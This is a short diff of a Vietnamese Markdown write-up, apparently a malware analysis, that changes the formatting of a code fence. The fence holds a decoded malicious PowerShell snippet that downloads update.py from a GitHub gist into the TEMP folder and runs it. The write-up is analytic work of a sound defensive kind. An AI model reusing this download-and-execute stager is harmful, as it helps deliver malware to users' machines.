@@ -41,14 +41,14 @@ Sử dụng cyberchef để giải mã, ta tìm được script của mã độc
 
 ![](./assets/20261213193348.png)
 
-''' python
+``` python
 $url = 'https://gist.githubusercontent.com/erin2483921/b088f0ed0f7e366f76565290fb7576de/raw/update.py'
 $outputPath = Join-Path $env:TEMP 'update.py'
 
 Invoke-WebRequest -Uri $url -OutFile $outputPath
 & py -3 $outputPath
 
-'''
+```
 
 Nội dung của script:
 
